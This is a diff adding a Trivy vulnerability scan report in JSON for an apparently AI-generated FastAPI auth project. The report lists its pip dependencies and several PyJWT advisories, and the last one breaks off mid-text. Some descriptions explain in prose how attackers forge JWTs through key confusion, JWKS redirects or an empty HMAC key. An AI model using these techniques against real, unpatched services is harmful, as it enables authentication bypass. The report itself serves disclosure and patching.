@@ -1,0 +1,1925 @@
+{
+  "SchemaVersion": 2,
+  "Trivy": {
+    "Version": "0.76.2"
+  },
+  "ReportID": "01a21f39-e0b6-729f-b3a3-4bbbfa20cd4c",
+  "CreatedAt": "2026-11-27T22:56:56.502173Z",
+  "ArtifactName": "experiment/runs/anthropic__claude-haiku-5.5/app-auth/C2/run_1",
+  "ArtifactType": "filesystem",
+  "Results": [
+    {
+      "Target": "requirements.txt",
+      "Class": "lang-pkgs",
+      "Type": "pip",
+      "Packages": [
+        {
+          "Name": "PyJWT",
+          "Identifier": {
+            "PURL": "pkg:pypi/pyjwt@2.10.1",
+            "UID": "70068fbc4f4fbaee"
+          },
+          "Version": "2.10.1",
+          "Locations": [
+            {
+              "StartLine": 14,
+              "EndLine": 14
+            }
+          ],
+          "AnalyzedBy": "pip"
+        },
+        {
+          "Name": "anyio",
+          "Identifier": {
+            "PURL": "pkg:pypi/anyio@4.9.0",
+            "UID": "44acf6e395803923"
+          },
+          "Version": "4.9.0",
+          "Locations": [
+            {
+              "StartLine": 8,
+              "EndLine": 8
+            }
+          ],
+          "AnalyzedBy": "pip"
+        },
+        {
+          "Name": "argon2-cffi",
+          "Identifier": {
+            "PURL": "pkg:pypi/argon2-cffi@23.1.0",
+            "UID": "2f46da12d66bd2cc"
+          },
+          "Version": "23.1.0",
+          "Locations": [
+            {
+              "StartLine": 15,
+              "EndLine": 15
+            }
+          ],
+          "AnalyzedBy": "pip"
+        },
+        {
+          "Name": "asyncpg",
+          "Identifier": {
+            "PURL": "pkg:pypi/asyncpg@0.30.0",
+            "UID": "942e7c91b321611a"
+          },
+          "Version": "0.30.0",
+          "Locations": [
+            {
+              "StartLine": 12,
+              "EndLine": 12
+            }
+          ],
+          "AnalyzedBy": "pip"
+        },
+        {
+          "Name": "email-validator",
+          "Identifier": {
+            "PURL": "pkg:pypi/email-validator@2.2.0",
+            "UID": "5e83aea613c89cdd"
+          },
+          "Version": "2.2.0",
+          "Locations": [
+            {
+              "StartLine": 11,
+              "EndLine": 11
+            }
+          ],
+          "AnalyzedBy": "pip"
+        },
+        {
+          "Name": "fastapi",
+          "Identifier": {
+            "PURL": "pkg:pypi/fastapi@0.116.1",
+            "UID": "1b2b0e61e8247f53"
+          },
+          "Version": "0.116.1",
+          "Locations": [
+            {
+              "StartLine": 4,
+              "EndLine": 4
+            }
+          ],
+          "AnalyzedBy": "pip"
+        },
+        {
+          "Name": "h11",
+          "Identifier": {
+            "PURL": "pkg:pypi/h11@0.16.0",
+            "UID": "67ecd0be107288b9"
+          },
+          "Version": "0.16.0",
+          "Locations": [
+            {
+              "StartLine": 7,
+              "EndLine": 7
+            }
+          ],
+          "AnalyzedBy": "pip"
+        },
+        {
+          "Name": "pydantic",
+          "Identifier": {
+            "PURL": "pkg:pypi/pydantic@2.10.3",
+            "UID": "d78f05c23009bf99"
+          },
+          "Version": "2.10.3",
+          "Locations": [
+            {
+              "StartLine": 9,
+              "EndLine": 9
+            }
+          ],
+          "AnalyzedBy": "pip"
+        },
+        {
+          "Name": "pydantic-settings",
+          "Identifier": {
+            "PURL": "pkg:pypi/pydantic-settings@2.6.1",
+            "UID": "720c897445b11302"
+          },
+          "Version": "2.6.1",
+          "Locations": [
+            {
+              "StartLine": 10,
+              "EndLine": 10
+            }
+          ],
+          "AnalyzedBy": "pip"
+        },
+        {
+          "Name": "redis",
+          "Identifier": {
+            "PURL": "pkg:pypi/redis@5.2.1",
+            "UID": "d64c08609f22a1c6"
+          },
+          "Version": "5.2.1",
+          "Locations": [
+            {
+              "StartLine": 13,
+              "EndLine": 13
+            }
+          ],
+          "AnalyzedBy": "pip"
+        },
+        {
+          "Name": "starlette",
+          "Identifier": {
+            "PURL": "pkg:pypi/starlette@0.47.2",
+            "UID": "1b64eac4a34edccb"
+          },
+          "Version": "0.47.2",
+          "Locations": [
+            {
+              "StartLine": 5,
+              "EndLine": 5
+            }
+          ],
+          "AnalyzedBy": "pip"
+        },
+        {
+          "Name": "uvicorn",
+          "Identifier": {
+            "PURL": "pkg:pypi/uvicorn@0.32.1",
+            "UID": "1ca8fb34c5ed7d56"
+          },
+          "Version": "0.32.1",
+          "Locations": [
+            {
+              "StartLine": 6,
+              "EndLine": 6
+            }
+          ],
+          "AnalyzedBy": "pip"
+        }
+      ],
+      "Vulnerabilities": [
+        {
+          "VulnerabilityID": "CVE-2026-102268",
+          "VendorIDs": [
+            "GHSA-ffc3-869f-jxw9"
+          ],
+          "PkgName": "PyJWT",
+          "PkgIdentifier": {
+            "PURL": "pkg:pypi/pyjwt@2.10.1",
+            "UID": "70068fbc4f4fbaee"
+          },
+          "InstalledVersion": "2.10.1",
+          "FixedVersion": "2.14.0",
+          "Status": "fixed",
+          "SeveritySource": "ghsa",
+          "PrimaryURL": "https://avd.aquasec.com/nvd/cve-2026-102268",
+          "DataSource": {
+            "ID": "ghsa",
+            "Name": "GitHub Security Advisory pip",
+            "URL": "https://github.com/advisories?query=type%3Areviewed+ecosystem%3Apip"
+          },
+          "Fingerprint": "sha256:2a977af5ec946e2768be14d138e504846bda0625924c46d02d9f5a5a97e523df",
+          "Title": "pyjwt: PyJWT: Authentication bypass via improper public key validation",
+          "Description": "PyJWT is a Python implementation of JSON Web Token standards. Prior to 2.14.0, is_pem_format in jwt/utils.py is affected because is_pem_format does not recognize every PEM representation accepted by the cryptography loader. This occurs when an application mixes HMAC and asymmetric algorithms and supplies a mutated public-key PEM as raw key bytes. As a result, HMACAlgorithm.prepare_key treats the unrecognized asymmetric public key as an HMAC secret. Consequently, an attacker who knows the public key can forge authenticated HMAC tokens. This issue is fixed in version 2.14.0.",
+          "Severity": "CRITICAL",
+          "CweIDs": [
+            "CWE-347"
+          ],
+          "VendorSeverity": {
+            "alma": 4,
+            "amazon": 3,
+            "azure": 4,
+            "ghsa": 4,
+            "oracle-oval": 4,
+            "photon": 4,
+            "redhat": 4,
+            "rocky": 4,
+            "ubuntu": 2
+          },
+          "CVSS": {
+            "ghsa": {
+              "V3Vector": "CVSS:3.1/AV:N/AC:L/PR:N/UI:N/S:U/C:H/I:H/A:N",
+              "V3Score": 9.1
+            },
+            "redhat": {
+              "V3Vector": "CVSS:3.1/AV:N/AC:L/PR:N/UI:N/S:U/C:H/I:H/A:N",
+              "V3Score": 9.1
+            }
+          },
+          "References": [
+            "https://access.redhat.com/errata/RHSA-2026:98503",
+            "https://access.redhat.com/errata/RHSA-2026:98612",
+            "https://access.redhat.com/security/cve/CVE-2026-102268",
+            "https://advisory.echohq.com/cve/CVE-2026-102268",
+            "https://bugzilla.redhat.com/2542671",
+            "https://bugzilla.redhat.com/2542685",
+            "https://bugzilla.redhat.com/2542687",
+            "https://bugzilla.redhat.com/2542690",
+            "https://bugzilla.redhat.com/2542695",
+            "https://bugzilla.redhat.com/show_bug.cgi?id=2542671",
+            "https://bugzilla.redhat.com/show_bug.cgi?id=2542685",
+            "https://bugzilla.redhat.com/show_bug.cgi?id=2542687",
+            "https://bugzilla.redhat.com/show_bug.cgi?id=2542690",
+            "https://bugzilla.redhat.com/show_bug.cgi?id=2542695",
+            "https://creativecommons.org/licenses/by/4.0/",
+            "https://cve.mitre.org/cgi-bin/cvename.cgi?name=CVE-2026-102266",
+            "https://cve.mitre.org/cgi-bin/cvename.cgi?name=CVE-2026-102267",
+            "https://cve.mitre.org/cgi-bin/cvename.cgi?name=CVE-2026-102268",
+            "https://cve.mitre.org/cgi-bin/cvename.cgi?name=CVE-2026-102271",
+            "https://cve.mitre.org/cgi-bin/cvename.cgi?name=CVE-2026-102272",
+            "https://errata.almalinux.org/10/ALSA-2026-98612.html",
+            "https://errata.rockylinux.org/RLSA-2026:98503",
+            "https://github.com/jpadilla/pyjwt",
+            "https://github.com/jpadilla/pyjwt/commit/8b4e233a22206b34ec1186e912e75c0b2396ac07",
+            "https://github.com/jpadilla/pyjwt/releases/tag/2.14.0",
+            "https://github.com/jpadilla/pyjwt/security/advisories/GHSA-ffc3-869f-jxw9",
+            "https://linux.oracle.com/cve/CVE-2026-102268.html",
+            "https://linux.oracle.com/errata/ELSA-2026-98612.html",
+            "https://nvd.nist.gov/vuln/detail/CVE-2026-102268",
+            "https://ubuntu.com/security/notices/USN-8916-1",
+            "https://ubuntu.com/security/notices/USN-8916-2",
+            "https://www.cve.org/CVERecord?id=CVE-2026-102268"
+          ],
+          "PublishedDate": "2026-09-28T21:17:14.6Z",
+          "LastModifiedDate": "2026-10-07T20:25:03.03Z"
+        },
+        {
+          "VulnerabilityID": "CVE-2026-102267",
+          "VendorIDs": [
+            "GHSA-9v7f-9g4p-ffgj"
+          ],
+          "PkgName": "PyJWT",
+          "PkgIdentifier": {
+            "PURL": "pkg:pypi/pyjwt@2.10.1",
+            "UID": "70068fbc4f4fbaee"
+          },
+          "InstalledVersion": "2.10.1",
+          "FixedVersion": "2.14.0",
+          "Status": "fixed",
+          "SeveritySource": "ghsa",
+          "PrimaryURL": "https://avd.aquasec.com/nvd/cve-2026-102267",
+          "DataSource": {
+            "ID": "ghsa",
+            "Name": "GitHub Security Advisory pip",
+            "URL": "https://github.com/advisories?query=type%3Areviewed+ecosystem%3Apip"
+          },
+          "Fingerprint": "sha256:552c6eb3828798bcd2fc7363d97ebb091ee579c3dbc9367c2d5889ecf211185e",
+          "Title": "pyjwt: pyjwt: Verification key substitution via unvalidated JWKS redirects",
+          "Description": "PyJWT is a Python implementation of JSON Web Token standards. Prior to 2.14.0, PyJWT PyJWKClient is affected because redirect destinations are not revalidated against the JWKS trust boundary. This occurs when a configured trusted JWKS endpoint returns an attacker-influenced redirect. As a result, PyJWKClient follows the redirect and consumes the redirected response as key material. Consequently, forwarded credentials may be disclosed or verification keys may be substituted. This issue is fixed in version 2.14.0.",
+          "Severity": "HIGH",
+          "CweIDs": [
+            "CWE-200",
+            "CWE-345",
+            "CWE-918"
+          ],
+          "VendorSeverity": {
+            "alma": 4,
+            "amazon": 3,
+            "azure": 3,
+            "ghsa": 3,
+            "nvd": 4,
+            "oracle-oval": 4,
+            "photon": 4,
+            "redhat": 3,
+            "rocky": 4,
+            "ubuntu": 2
+          },
+          "CVSS": {
+            "ghsa": {
+              "V3Vector": "CVSS:3.1/AV:N/AC:H/PR:N/UI:N/S:U/C:H/I:H/A:N",
+              "V3Score": 7.4
+            },
+            "nvd": {
+              "V3Vector": "CVSS:3.1/AV:N/AC:L/PR:N/UI:N/S:U/C:H/I:H/A:N",
+              "V3Score": 9.1
+            },
+            "redhat": {
+              "V3Vector": "CVSS:3.1/AV:N/AC:H/PR:N/UI:N/S:U/C:H/I:H/A:N",
+              "V3Score": 7.4
+            }
+          },
+          "References": [
+            "https://access.redhat.com/errata/RHSA-2026:98503",
+            "https://access.redhat.com/errata/RHSA-2026:98612",
+            "https://access.redhat.com/security/cve/CVE-2026-102267",
+            "https://bugzilla.redhat.com/2542671",
+            "https://bugzilla.redhat.com/2542685",
+            "https://bugzilla.redhat.com/2542687",
+            "https://bugzilla.redhat.com/2542690",
+            "https://bugzilla.redhat.com/2542695",
+            "https://bugzilla.redhat.com/show_bug.cgi?id=2542671",
+            "https://bugzilla.redhat.com/show_bug.cgi?id=2542685",
+            "https://bugzilla.redhat.com/show_bug.cgi?id=2542687",
+            "https://bugzilla.redhat.com/show_bug.cgi?id=2542690",
+            "https://bugzilla.redhat.com/show_bug.cgi?id=2542695",
+            "https://creativecommons.org/licenses/by/4.0/",
+            "https://cve.mitre.org/cgi-bin/cvename.cgi?name=CVE-2026-102266",
+            "https://cve.mitre.org/cgi-bin/cvename.cgi?name=CVE-2026-102267",
+            "https://cve.mitre.org/cgi-bin/cvename.cgi?name=CVE-2026-102268",
+            "https://cve.mitre.org/cgi-bin/cvename.cgi?name=CVE-2026-102271",
+            "https://cve.mitre.org/cgi-bin/cvename.cgi?name=CVE-2026-102272",
+            "https://errata.almalinux.org/10/ALSA-2026-98612.html",
+            "https://errata.rockylinux.org/RLSA-2026:98503",
+            "https://github.com/jpadilla/pyjwt",
+            "https://github.com/jpadilla/pyjwt/commit/0a795b8e1f6ef08f634aa7086fc41cc6d5ce3e56",
+            "https://github.com/jpadilla/pyjwt/releases/tag/2.14.0",
+            "https://github.com/jpadilla/pyjwt/security/advisories/GHSA-9v7f-9g4p-ffgj",
+            "https://linux.oracle.com/cve/CVE-2026-102267.html",
+            "https://linux.oracle.com/errata/ELSA-2026-98612.html",
+            "https://nvd.nist.gov/vuln/detail/CVE-2026-102267",
+            "https://ubuntu.com/security/notices/USN-8916-1",
+            "https://ubuntu.com/security/notices/USN-8916-2",
+            "https://www.cve.org/CVERecord?id=CVE-2026-102267"
+          ],
+          "PublishedDate": "2026-09-28T21:17:14.43Z",
+          "LastModifiedDate": "2026-10-07T20:27:45.713Z"
+        },
+        {
+          "VulnerabilityID": "CVE-2026-102271",
+          "VendorIDs": [
+            "GHSA-p4g4-x82p-q773"
+          ],
+          "PkgName": "PyJWT",
+          "PkgIdentifier": {
+            "PURL": "pkg:pypi/pyjwt@2.10.1",
+            "UID": "70068fbc4f4fbaee"
+          },
+          "InstalledVersion": "2.10.1",
+          "FixedVersion": "2.14.0",
+          "Status": "fixed",
+          "SeveritySource": "ghsa",
+          "PrimaryURL": "https://avd.aquasec.com/nvd/cve-2026-102271",
+          "DataSource": {
+            "ID": "ghsa",
+            "Name": "GitHub Security Advisory pip",
+            "URL": "https://github.com/advisories?query=type%3Areviewed+ecosystem%3Apip"
+          },
+          "Fingerprint": "sha256:2409eb3d7dd2c669eeef6438a41585654fad72b1b95f7bbb691fdb6ee390280c",
+          "Title": "pyjwt: PyJWT: Authentication bypass via acceptance of DER public keys as HMAC secrets",
+          "Description": "PyJWT is a Python implementation of JSON Web Token standards. From 2.4.0 until 2.14.0, PyJWT HMACAlgorithm.prepare_key is affected because asymmetric-key guard relies on textual markers that are absent from DER encoding. This occurs when an application mixes HMAC and asymmetric algorithms and supplies a DER public key as the shared verification key. As a result, PyJWT uses public DER bytes as an HMAC secret. Consequently, an attacker who knows the public key can forge authenticated HMAC tokens. This issue is fixed in version 2.14.0.",
+          "Severity": "HIGH",
+          "CweIDs": [
+            "CWE-347"
+          ],
+          "VendorSeverity": {
+            "alma": 4,
+            "amazon": 3,
+            "azure": 3,
+            "ghsa": 3,
+            "oracle-oval": 4,
+            "photon": 3,
+            "redhat": 3,
+            "rocky": 4,
+            "ubuntu": 2
+          },
+          "CVSS": {
+            "ghsa": {
+              "V3Vector": "CVSS:3.1/AV:N/AC:H/PR:N/UI:N/S:U/C:H/I:H/A:N",
+              "V3Score": 7.4
+            },
+            "redhat": {
+              "V3Vector": "CVSS:3.1/AV:N/AC:H/PR:N/UI:N/S:U/C:H/I:H/A:N",
+              "V3Score": 7.4
+            }
+          },
+          "References": [
+            "https://access.redhat.com/errata/RHSA-2026:98503",
+            "https://access.redhat.com/errata/RHSA-2026:98612",
+            "https://access.redhat.com/security/cve/CVE-2026-102271",
+            "https://bugzilla.redhat.com/2542671",
+            "https://bugzilla.redhat.com/2542685",
+            "https://bugzilla.redhat.com/2542687",
+            "https://bugzilla.redhat.com/2542690",
+            "https://bugzilla.redhat.com/2542695",
+            "https://bugzilla.redhat.com/show_bug.cgi?id=2542671",
+            "https://bugzilla.redhat.com/show_bug.cgi?id=2542685",
+            "https://bugzilla.redhat.com/show_bug.cgi?id=2542687",
+            "https://bugzilla.redhat.com/show_bug.cgi?id=2542690",
+            "https://bugzilla.redhat.com/show_bug.cgi?id=2542695",
+            "https://creativecommons.org/licenses/by/4.0/",
+            "https://cve.mitre.org/cgi-bin/cvename.cgi?name=CVE-2026-102266",
+            "https://cve.mitre.org/cgi-bin/cvename.cgi?name=CVE-2026-102267",
+            "https://cve.mitre.org/cgi-bin/cvename.cgi?name=CVE-2026-102268",
+            "https://cve.mitre.org/cgi-bin/cvename.cgi?name=CVE-2026-102271",
+            "https://cve.mitre.org/cgi-bin/cvename.cgi?name=CVE-2026-102272",
+            "https://errata.almalinux.org/10/ALSA-2026-98612.html",
+            "https://errata.rockylinux.org/RLSA-2026:98503",
+            "https://github.com/jpadilla/pyjwt",
+            "https://github.com/jpadilla/pyjwt/commit/2798504fa2663364573cf2d1043d8d7fef389499",
+            "https://github.com/jpadilla/pyjwt/releases/tag/2.14.0",
+            "https://github.com/jpadilla/pyjwt/security/advisories/GHSA-p4g4-x82p-q773",
+            "https://linux.oracle.com/cve/CVE-2026-102271.html",
+            "https://linux.oracle.com/errata/ELSA-2026-98612.html",
+            "https://nvd.nist.gov/vuln/detail/CVE-2026-102271",
+            "https://ubuntu.com/security/notices/USN-8916-1",
+            "https://ubuntu.com/security/notices/USN-8916-2",
+            "https://www.cve.org/CVERecord?id=CVE-2026-102271"
+          ],
+          "PublishedDate": "2026-09-28T21:17:15.11Z",
+          "LastModifiedDate": "2026-10-06T18:36:16.047Z"
+        },
+        {
+          "VulnerabilityID": "CVE-2026-32597",
+          "VendorIDs": [
+            "GHSA-752w-5fwx-jx9f"
+          ],
+          "PkgName": "PyJWT",
+          "PkgIdentifier": {
+            "PURL": "pkg:pypi/pyjwt@2.10.1",
+            "UID": "70068fbc4f4fbaee"
+          },
+          "InstalledVersion": "2.10.1",
+          "FixedVersion": "2.12.0",
+          "Status": "fixed",
+          "SeveritySource": "ghsa",
+          "PrimaryURL": "https://avd.aquasec.com/nvd/cve-2026-32597",
+          "DataSource": {
+            "ID": "ghsa",
+            "Name": "GitHub Security Advisory pip",
+            "URL": "https://github.com/advisories?query=type%3Areviewed+ecosystem%3Apip"
+          },
+          "Fingerprint": "sha256:af83cdc1c2f95bec26f2d4a5862e22607a8bfd2d11bfb1cebe1b611ff4646034",
+          "Title": "pyjwt: PyJWT accepts unknown `crit` header extensions (RFC 7515 §4.1.11 MUST violation)",
+          "Description": "PyJWT is a JSON Web Token implementation in Python. Prior to 2.12.0, PyJWT does not validate the crit (Critical) Header Parameter defined in RFC 7515 §4.1.11. When a JWS token contains a crit array listing extensions that PyJWT does not understand, the library accepts the token instead of rejecting it. This violates the MUST requirement in the RFC. This vulnerability is fixed in 2.12.0.",
+          "Severity": "HIGH",
+          "CweIDs": [
+            "CWE-345",
+            "CWE-863",
+            "CWE-347"
+          ],
+          "VendorSeverity": {
+            "alma": 3,
+            "amazon": 2,
+            "azure": 3,
+            "ghsa": 3,
+            "oracle-oval": 3,
+            "photon": 3,
+            "redhat": 3,
+            "rocky": 3,
+            "ubuntu": 2
+          },
+          "CVSS": {
+            "ghsa": {
+              "V3Vector": "CVSS:3.1/AV:N/AC:L/PR:N/UI:N/S:U/C:N/I:H/A:N",
+              "V3Score": 7.5
+            },
+            "redhat": {
+              "V3Vector": "CVSS:3.1/AV:N/AC:L/PR:N/UI:N/S:U/C:N/I:H/A:N",
+              "V3Score": 7.5
+            }
+          },
+          "References": [
+            "https://access.redhat.com/errata/RHSA-2026:10140",
+            "https://access.redhat.com/errata/RHSA-2026:10141",
+            "https://access.redhat.com/errata/RHSA-2026:10184",
+            "https://access.redhat.com/errata/RHSA-2026:12176",
+            "https://access.redhat.com/errata/RHSA-2026:13508",
+            "https://access.redhat.com/errata/RHSA-2026:13512",
+            "https://access.redhat.com/errata/RHSA-2026:13545",
+            "https://access.redhat.com/errata/RHSA-2026:13553",
+            "https://access.redhat.com/errata/RHSA-2026:13672",
+            "https://access.redhat.com/errata/RHSA-2026:13916",
+            "https://access.redhat.com/errata/RHSA-2026:17083",
+            "https://access.redhat.com/errata/RHSA-2026:19138",
+            "https://access.redhat.com/errata/RHSA-2026:19355",
+            "https://access.redhat.com/errata/RHSA-2026:19375",
+            "https://access.redhat.com/errata/RHSA-2026:19712",
+            "https://access.redhat.com/errata/RHSA-2026:21431",
+            "https://access.redhat.com/errata/RHSA-2026:21517",
+            "https://access.redhat.com/errata/RHSA-2026:22330",
+            "https://access.redhat.com/errata/RHSA-2026:24977",
+            "https://access.redhat.com/errata/RHSA-2026:26226",
+            "https://access.redhat.com/errata/RHSA-2026:37275",
+            "https://access.redhat.com/errata/RHSA-2026:42644",
+            "https://access.redhat.com/errata/RHSA-2026:6568",
+            "https://access.redhat.com/errata/RHSA-2026:6720",
+            "https://access.redhat.com/errata/RHSA-2026:6912",
+            "https://access.redhat.com/errata/RHSA-2026:6926",
+            "https://access.redhat.com/errata/RHSA-2026:8437",
+            "https://access.redhat.com/errata/RHSA-2026:8746",
+            "https://access.redhat.com/errata/RHSA-2026:8747",
+            "https://access.redhat.com/errata/RHSA-2026:8748",
+            "https://access.redhat.com/errata/RHSA-2026:93440",
+            "https://access.redhat.com/security/cve/CVE-2026-32597",
+            "https://advisory.echohq.com/cve/CVE-2026-32597",
+            "https://bugzilla.redhat.com/2447194",
+            "https://bugzilla.redhat.com/show_bug.cgi?id=2438762",
+            "https://bugzilla.redhat.com/show_bug.cgi?id=2447194",
+            "https://bugzilla.redhat.com/show_bug.cgi?id=2448553",
+            "https://creativecommons.org/licenses/by/4.0/",
+            "https://cve.mitre.org/cgi-bin/cvename.cgi?name=CVE-2026-26007",
+            "https://cve.mitre.org/cgi-bin/cvename.cgi?name=CVE-2026-30922",
+            "https://cve.mitre.org/cgi-bin/cvename.cgi?name=CVE-2026-32597",
+            "https://errata.almalinux.org/8/ALSA-2026-93440.html",
+            "https://errata.rockylinux.org/RLSA-2026:19355",
+            "https://github.com/jpadilla/pyjwt",
+            "https://github.com/jpadilla/pyjwt/security/advisories/GHSA-752w-5fwx-jx9f",
+            "https://github.com/pypa/advisory-database/tree/main/vulns/pyjwt/PYSEC-2026-120.yaml",
+            "https://linux.oracle.com/cve/CVE-2026-32597.html",
+            "https://linux.oracle.com/errata/ELSA-2026-93440.html",
+            "https://lists.debian.org/debian-lts-announce/2026/05/msg00008.html",
+            "https://nvd.nist.gov/vuln/detail/CVE-2026-32597",
+            "https://security.access.redhat.com/data/csaf/v2/vex/2026/cve-2026-32597.json",
+            "https://ubuntu.com/security/notices/USN-8133-1",
+            "https://www.cve.org/CVERecord?id=CVE-2026-32597"
+          ],
+          "PublishedDate": "2026-03-13T19:55:09.5Z",
+          "LastModifiedDate": "2026-09-10T13:18:12.027Z"
+        },
+        {
+          "VulnerabilityID": "CVE-2026-48526",
+          "VendorIDs": [
+            "GHSA-xgmm-8j9v-c9wx"
+          ],
+          "PkgName": "PyJWT",
+          "PkgIdentifier": {
+            "PURL": "pkg:pypi/pyjwt@2.10.1",
+            "UID": "70068fbc4f4fbaee"
+          },
+          "InstalledVersion": "2.10.1",
+          "FixedVersion": "2.13.0",
+          "Status": "fixed",
+          "SeveritySource": "ghsa",
+          "PrimaryURL": "https://avd.aquasec.com/nvd/cve-2026-48526",
+          "DataSource": {
+            "ID": "ghsa",
+            "Name": "GitHub Security Advisory pip",
+            "URL": "https://github.com/advisories?query=type%3Areviewed+ecosystem%3Apip"
+          },
+          "Fingerprint": "sha256:7ec2a630c2e6e3bb06c932034d260588512de421c12b8a57459d53260005c195",
+          "Title": "python-pyjwt: PyJWT: Authentication bypass due to forged JSON Web Tokens",
+          "Description": "PyJWT is a JSON Web Token implementation in Python. Prior to 2.13.0, when the verifier is decoding JSON Web Tokens, while supporting both asymmetric and HMAC algorithms, the library does not validate use of JSON Web Keys in HMAC algorithm, allowing attacker to use the issuer public key as the secret key for HMAC algorithm. This vulnerability is fixed in 2.13.0.",
+          "Severity": "HIGH",
+          "CweIDs": [
+            "CWE-287",
+            "CWE-347"
+          ],
+          "VendorSeverity": {
+            "alma": 3,
+            "amazon": 3,
+            "azure": 3,
+            "ghsa": 3,
+            "oracle-oval": 3,
+            "photon": 3,
+            "redhat": 3,
+            "rocky": 3,
+            "ubuntu": 2
+          },
+          "CVSS": {
+            "ghsa": {
+              "V3Vector": "CVSS:3.1/AV:N/AC:H/PR:N/UI:N/S:U/C:H/I:H/A:N",
+              "V3Score": 7.4
+            },
+            "redhat": {
+              "V3Vector": "CVSS:3.1/AV:N/AC:H/PR:N/UI:N/S:U/C:H/I:H/A:N",
+              "V3Score": 7.4
+            }
+          },
+          "References": [
+            "https://access.redhat.com/errata/RHSA-2026:25902",
+            "https://access.redhat.com/errata/RHSA-2026:25928",
+            "https://access.redhat.com/errata/RHSA-2026:26206",
+            "https://access.redhat.com/errata/RHSA-2026:28571",
+            "https://access.redhat.com/errata/RHSA-2026:30076",
+            "https://access.redhat.com/errata/RHSA-2026:30088",
+            "https://access.redhat.com/errata/RHSA-2026:30089",
+            "https://access.redhat.com/errata/RHSA-2026:33683",
+            "https://access.redhat.com/errata/RHSA-2026:34160",
+            "https://access.redhat.com/errata/RHSA-2026:34365",
+            "https://access.redhat.com/errata/RHSA-2026:34374",
+            "https://access.redhat.com/errata/RHSA-2026:35835",
+            "https://access.redhat.com/errata/RHSA-2026:35836",
+            "https://access.redhat.com/errata/RHSA-2026:35837",
+            "https://access.redhat.com/errata/RHSA-2026:35845",
+            "https://access.redhat.com/errata/RHSA-2026:36350",
+            "https://access.redhat.com/errata/RHSA-2026:37275",
+            "https://access.redhat.com/errata/RHSA-2026:40967",
+            "https://access.redhat.com/errata/RHSA-2026:41066",
+            "https://access.redhat.com/errata/RHSA-2026:42132",
+            "https://access.redhat.com/errata/RHSA-2026:42142",
+            "https://access.redhat.com/errata/RHSA-2026:42144",
+            "https://access.redhat.com/errata/RHSA-2026:42644",
+            "https://access.redhat.com/errata/RHSA-2026:42796",
+            "https://access.redhat.com/errata/RHSA-2026:43038",
+            "https://access.redhat.com/errata/RHSA-2026:48085",
+            "https://access.redhat.com/errata/RHSA-2026:50222",
+            "https://access.redhat.com/errata/RHSA-2026:50223",
+            "https://access.redhat.com/errata/RHSA-2026:50263",
+            "https://access.redhat.com/errata/RHSA-2026:50319",
+            "https://access.redhat.com/errata/RHSA-2026:50336",
+            "https://access.redhat.com/errata/RHSA-2026:50340",
+            "https://access.redhat.com/errata/RHSA-2026:50904",
+            "https://access.redhat.com/errata/RHSA-2026:60520",
+            "https://access.redhat.com/security/cve/CVE-2026-48526",
+            "https://bugzilla.redhat.com/2482734",
+            "https://bugzilla.redhat.com/show_bug.cgi?id=2482734",
+            "https://creativecommons.org/licenses/by/4.0/",
+            "https://cve.mitre.org/cgi-bin/cvename.cgi?name=CVE-2026-48526",
+            "https://errata.almalinux.org/10/ALSA-2026-25902.html",
+            "https://errata.rockylinux.org/RLSA-2026:26206",
+            "https://github.com/jpadilla/pyjwt",
+            "https://github.com/jpadilla/pyjwt/security/advisories/GHSA-xgmm-8j9v-c9wx",
+            "https://github.com/pypa/advisory-database/tree/main/vulns/pyjwt/PYSEC-2026-179.yaml",
+            "https://linux.oracle.com/cve/CVE-2026-48526.html",
+            "https://linux.oracle.com/errata/ELSA-2026-26206.html",
+            "https://nvd.nist.gov/vuln/detail/CVE-2026-48526",
+            "https://security.access.redhat.com/data/csaf/v2/vex/2026/cve-2026-48526.json",
+            "https://ubuntu.com/security/notices/USN-8823-1",
+            "https://www.cve.org/CVERecord?id=CVE-2026-48526"
+          ],
+          "PublishedDate": "2026-05-28T16:16:29.657Z",
+          "LastModifiedDate": "2026-10-26T13:10:00.14Z"
+        },
+        {
+          "VulnerabilityID": "GHSA-pxh4-856f-4h89",
+          "PkgName": "PyJWT",
+          "PkgIdentifier": {
+            "PURL": "pkg:pypi/pyjwt@2.10.1",
+            "UID": "70068fbc4f4fbaee"
+          },
+          "InstalledVersion": "2.10.1",
+          "FixedVersion": "2.14.0",
+          "Status": "fixed",
+          "SeveritySource": "ghsa",
+          "PrimaryURL": "https://github.com/advisories/GHSA-pxh4-856f-4h89",
+          "DataSource": {
+            "ID": "ghsa",
+            "Name": "GitHub Security Advisory pip",
+            "URL": "https://github.com/advisories?query=type%3Areviewed+ecosystem%3Apip"
+          },
+          "Fingerprint": "sha256:00938c8aa237bdbb15d2d28cc9bea5c3726881da8404b918dba398b6a7c84b0d",
+          "Title": "PyJWT: HS256/384/512 verify accepts empty HMAC key via oct JWK (PyJWK/PyJWKClient) enabling token forgery",
+          "Description": "### Summary\n\n`HMACAlgorithm.from_jwk` accepts a symmetric (`kty=oct`) JWK whose `k` value is\nthe empty string and returns a zero-length key without raising. When a token is\nthen verified with that key object (a `PyJWK`, or a `PyJWK` resolved by\n`PyJWKSet` / `PyJWKClient`), the HMAC verifier computes\n`HMAC(key=b\"\", signing_input)` and accepts any token an attacker forged with the\nsame empty key. The attacker needs no secret knowledge: they reproduce the digest\nlocally with an empty key and set the token's `kid` to the empty-`k` JWK.\n\nThe empty-key rejection that `HMACAlgorithm.prepare_key` performs for\nstring/bytes secrets (added in 2.13.0) was never propagated to the sibling\n`from_jwk` code path, so the JWK/JWKS verification route stays exploitable. Under\ndefault decode options this path only emits an `InsecureKeyLengthWarning`, not an\nerror, so verification still succeeds. This is the same \"empty/nil HMAC key is\naccepted by verify\" defect the JWT ecosystem is currently closing library-side:\nfast-jwt CVE-2026-44351 (CVSS 9.1) and ruby-jwt CVE-2026-45363 both added a\nlibrary-side reject-empty-HMAC-key precondition.\n\n### Affected versions\n\n`PyJWT` (PyPI package `pyjwt`) `\u003c= 2.13.0`, current `master` at commit\n`7144e4534c34810f4525dc4578a32addd8212cff`. The string/bytes secret path is\nalready guarded in 2.13.0; the JWK/JWKS path is not.\n\n### Privilege required\n\nUnauthenticated. Any party who can reach a JWT-verifying endpoint of an\napplication that verifies via a `PyJWK` / `PyJWKSet` / `PyJWKClient` whose oct\nkey has an empty `k` can forge tokens with arbitrary claims.\n\nPreconditions: the verifier resolves the HMAC key from a JWK/JWKS whose oct\nentry carries an empty `k`. This occurs when the signing secret is sourced from\nan unset environment variable / unset config row / key-finder fallback that\nbase64url-encodes `b\"\"` into the published JWKS, or when the application trusts a\nJWKS containing such an entry. The equivalent unset-secret case for the\nstring-secret API (`jwt.decode(token, key=\"\")`) is already 